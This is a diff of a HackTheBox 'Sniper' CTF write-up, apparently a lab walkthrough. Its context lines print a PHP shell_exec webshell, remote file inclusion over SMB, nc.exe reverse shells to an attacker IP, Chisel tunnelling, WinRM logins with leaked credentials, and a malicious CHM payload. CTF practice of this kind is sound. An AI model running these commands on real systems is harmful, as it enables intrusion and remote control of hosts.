@@ -1,22 +1,9 @@
 ---
 description: >-
-  Sniper HackTheBox Medium Windows machine writeup covering Local File Inclusion (LFI), Remote
-  File Inclusion (RFI) (Failed), Remote File Inclusion through SMB Server (net usershare
-  technique) (Success), Creating a webshell and achieving remote command execution (RCE),
-  with practical enumeration, exploitation, foothold, and privilege escalation notes.
+  Sniper HackTheBox Medium Windows machine writeup covering Local File Inclusion
+  (LFI), Remote File Inclusion (RFI) (Failed), Remote File Inclusion through SMB
+  Server (net usershare technique) (Success)
 icon: windows
-tags:
-  - ctf-writeup
-  - hackthebox
-  - hackthebox-machine
-  - windows
-  - medium
-  - sniper
-  - local-file-inclusion-lfi
-  - remote-file-inclusion-rfi-failed
-  - information-leakage-user-pivoting
-  - penetration-testing
-  - privilege-escalation
 layout:
   width: default
   title:
@@ -35,6 +22,18 @@ layout:
     visible: false
   actions:
     visible: true
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - windows
+  - medium
+  - sniper
+  - local-file-inclusion-lfi
+  - remote-file-inclusion-rfi-failed
+  - information-leakage-user-pivoting
+  - penetration-testing
+  - privilege-escalation
 ---
 
 # Sniper HackTheBox Writeup
@@ -184,7 +183,7 @@ echo "<pre>" . shell_exec($_GET['cmd']) . "</pre>";
 ?>
 ```
 
-/*/* Order execution via SMB/*/*
+/_/_ Order execution via SMB/_/_
 
 ```bash
 //10.10.14.3/share/cmd.php&cmd=<command>
@@ -200,23 +199,20 @@ Using the following URL, we executed the `whoami` command:
 
 ### Reverse Shell (nc.exe)
 
-**Download `nc.exe` for shell reverse:**/
-We recovered the `nc.exe` binary from the running tools in `/usr/share/SecLists/Web-Shells/FuzzDB/nc.exe` and copied it to the working directory.
+**Download `nc.exe` for shell reverse:**/ We recovered the `nc.exe` binary from the running tools in `/usr/share/SecLists/Web-Shells/FuzzDB/nc.exe` and copied it to the working directory.
 
 ```bash
 locate nc.exe 
 cp /usr/share/SecLists/Web-Shells/FuzzDB/nc.exe .
 ```
 
-**Listen to port 443:**/
-We set up a lister with `nc` to listen on port 443:
+**Listen to port 443:**/ We set up a lister with `nc` to listen on port 443:
 
 ```bash
 rlwrap nc -nvlp 443
 ```
 
-**Execution of the reverse shell via SMB:**/
-We then launched a shell reverse by pointing the `cmd` parameter to our file
+**Execution of the reverse shell via SMB:**/ We then launched a shell reverse by pointing the `cmd` parameter to our file
 
 ```
 ?lang=//10.10.14.3/share/cmd.php&cmd=//10.10.14.3/share/nc.exe -e cmd 10.10.14.3 443
@@ -228,8 +224,7 @@ So we got a shell reverse to our machine.
 
 ## Privilege Escalation
 
-**Search for sensitive files:**/
-We searched for sensitive information in PHP files and found the `db.php` file containing database credentials:
+**Search for sensitive files:**/ We searched for sensitive information in PHP files and found the `db.php` file containing database credentials:
 
 * User: `dbuser`
 * Password: `36mEAhz/B8xQ~2VM`
@@ -256,7 +251,7 @@ crackmapexec smb 10.10.10.151 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
 
 <figure><img src="../../../.gitbook/assets/image (2489).png" alt="" width="563"><figcaption></figcaption></figure>
 
-/*/* Analysis of open ports:/*/*
+/_/_ Analysis of open ports:/_/_
 
 The port required for the remote connection (port 5985, used by WinRM) was not open externally, but internal. We used `netstat` to check listening ports on the target machine:
 
@@ -298,8 +293,7 @@ Then we created a `PSCredential` object to be able to execute remote commands on
 $cred = New-Object System.Management.Automation.PSCredential($user, $password)
 ```
 
-**Execution of remote controls:**/
-We used the following command to run `whoami` remotely and validate access:
+**Execution of remote controls:**/ We used the following command to run `whoami` remotely and validate access:
 
 ```powershell
 Invoke-Command -Credential $cred -ComputerName Sniper -ScriptBlock {whoami}
@@ -309,8 +303,7 @@ Invoke-Command -Credential $cred -ComputerName Sniper -ScriptBlock {whoami}
 
 <figure><img src="../../../.gitbook/assets/{C164E196-15F9-47E9-8181-332E588D62FD}.png" alt=""><figcaption></figcaption></figure>
 
-**Reverse shell :**/
-To obtain full access to the system, we put in place a lister at port 4444:
+**Reverse shell :**/ To obtain full access to the system, we put in place a lister at port 4444:
 
 ```bash
 rlwrap nc -nlvp 4444
@@ -330,8 +323,7 @@ Invoke-Command -Credential $cred -ComputerName Sniper -ScriptBlock {//10.10.14.3
 
 {% embed url="https://github.com/jpillora/chisel/releases" %}
 
-**Download and prepare files:**/
-We downloaded the compressed **Chisel** files, namely:
+**Download and prepare files:**/ We downloaded the compressed **Chisel** files, namely:
 
 * `chisel-linux`
 * `chisel-windows.exe`
@@ -348,8 +340,7 @@ copy //10.10.14.3/smb/chisel-windows.exe chisel-windows.exe
 
 <figure><img src="../../../.gitbook/assets/image (2493).png" alt=""><figcaption></figcaption></figure>
 
-**Tapping on the attacking machine with Chisel:**/
-We launched **Chisel** in server mode on the attacking machine on port 8888:
+**Tapping on the attacking machine with Chisel:**/ We launched **Chisel** in server mode on the attacking machine on port 8888:
 
 ```bash
 ./chisel-linux server -p 8888 -reverse
@@ -363,13 +354,11 @@ chisel-windows.exe client 10.10.14.3:8888 R:5985:127.0.0.1:5985
 
 <figure><img src="../../../.gitbook/assets/{67FDA5FA-CB70-4448-A6D8-C4DFFDA14342}.png" alt=""><figcaption></figcaption></figure>
 
-**Redirected port verification with `lsof`:**/
-We checked that port 5985 was well tuned after redirection with the command:
+**Redirected port verification with `lsof`:**/ We checked that port 5985 was well tuned after redirection with the command:
 
 <figure><img src="../../../.gitbook/assets/image (2494).png" alt=""><figcaption></figcaption></figure>
 
-**Login with WinRM:**/
-We used **CrackMapExec** to test the connection via **WinRM** on port 5985 redirected:
+**Login with WinRM:**/ We used **CrackMapExec** to test the connection via **WinRM** on port 5985 redirected:
 
 ```bash
 crackmapexec winrm 10.10.14.3 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
@@ -379,8 +368,7 @@ crackmapexec winrm 10.10.14.3 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
 
 <figure><img src="../../../.gitbook/assets/{7D3C96BD-38E1-4A27-ABBD-256E01F7E278}.png" alt=""><figcaption></figcaption></figure>
 
-**Final connection with Evil-WinRM:**/
-Finally, we used **Evil-WinRM** to obtain a remote shell as **Chris**:
+**Final connection with Evil-WinRM:**/ Finally, we used **Evil-WinRM** to obtain a remote shell as **Chris**:
 
 ```bash
 evil-winrm -i 10.10.14.3 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
@@ -390,8 +378,7 @@ evil-winrm -i 10.10.14.3 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
 
 <figure><img src="../../../.gitbook/assets/{28DB7A19-C223-4B29-9A72-A37E0D642FA8}.png" alt=""><figcaption></figcaption></figure>
 
-**Exploration of the directory "docs":**/
-In the root of **Windows**, we found a folder **docs** containing a `note.txt` file with the following message:
+**Exploration of the directory "docs":**/ In the root of **Windows**, we found a folder **docs** containing a `note.txt` file with the following message:
 
 <figure><img src="../../../.gitbook/assets/image (2495).png" alt=""><figcaption></figcaption></figure>
 
@@ -399,11 +386,9 @@ In the root of **Windows**, we found a folder **docs** containing a `note.txt` f
 >
 > Your PHP skills are really bad. Contact Yamitenshi to teach you how to use it, then fix the site because there are a lot of bugs on it. I also hope you prepared the documentation for our new application. Put her down here when you're done.
 >
-> Cordialement,/
-> Sniper CEO.
+> Cordialement,/ Sniper CEO.
 
-**Search for documentation in the system:**/
-We looked for the documentation mentioned by the CEO and found it in the **Downloads** directory under the **instructions.chm** file.
+**Search for documentation in the system:**/ We looked for the documentation mentioned by the CEO and found it in the **Downloads** directory under the **instructions.chm** file.
 
 <figure><img src="../../../.gitbook/assets/image (2496).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -413,8 +398,7 @@ After finding out that the CEO was looking to view **CHM** files in the **docs**
 
 {% embed url="https://github.com/samratashok/nishang/blob/master/Client/Out-CHM.ps1" %}
 
-**Download HTML Help Tool:**/
-We downloaded **HTML Help** and used a PowerShell script to create a malicious CHM file
+**Download HTML Help Tool:**/ We downloaded **HTML Help** and used a PowerShell script to create a malicious CHM file
 
 * [HTML Help](https://archive.org/download/htmlhelp/htmlhelp.exe)
 
@@ -432,23 +416,20 @@ Out-CHM -Payload "//10.10.14.3/smb/nc.exe -e cmd 10.10.14.3 443" -HHCPath "C:/Pr
 
 <figure><img src="../../../.gitbook/assets/{D4FF2C78-CD9D-40A8-9E2F-1A38954D0959}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Injection of malicious CHM file into target directory:**/
-We have configured an SMB server on our attack machine to transfer the malicious file to the target Windows machine:
+**Injection of malicious CHM file into target directory:**/ We have configured an SMB server on our attack machine to transfer the malicious file to the target Windows machine:
 
 ```bash
 smbserver.py smbFolder $(pwd) -smb2support -username jordan -password jordan1234
 ```
 
-/*/* Connect to SMB sharing from the victim machine:/*/*/
-From the target Windows machine, we mounted SMB sharing and copied the malicious `doc.chm` file:
+/_/_ Connect to SMB sharing from the victim machine:/_/_/ From the target Windows machine, we mounted SMB sharing and copied the malicious `doc.chm` file:
 
 ```powershell
 net use x: //192.168.0.190/smbFolder /user:jordan jordan1234
 copy ./doc.chm x:/doc.chm
 ```
 
-**Tapping for reverse shell:**/
-We launched a lister on our attacking machine, waiting for a reverse shell connection:
+**Tapping for reverse shell:**/ We launched a lister on our attacking machine, waiting for a reverse shell connection:
 
 ```bash
 rlwrap nc -nlvp 443
@@ -458,8 +439,7 @@ rlwrap nc -nlvp 443
 
 <figure><img src="../../../.gitbook/assets/image (1034).png" alt="" width="563"><figcaption></figcaption></figure>
 
-/*/* Problem encountered:/*/*/
-Although the CHM file was viewed, we did not receive a reverse shell. However, we managed to capture a **SMB Relay V2** on our server. This provided us with a hash of authentication for user `Administrator`
+/_/_ Problem encountered:/_/_/ Although the CHM file was viewed, we did not receive a reverse shell. However, we managed to capture a **SMB Relay V2** on our server. This provided us with a hash of authentication for user `Administrator`
 
 <figure><img src="../../../.gitbook/assets/image (1035).png" alt=""><figcaption></figcaption></figure>
 
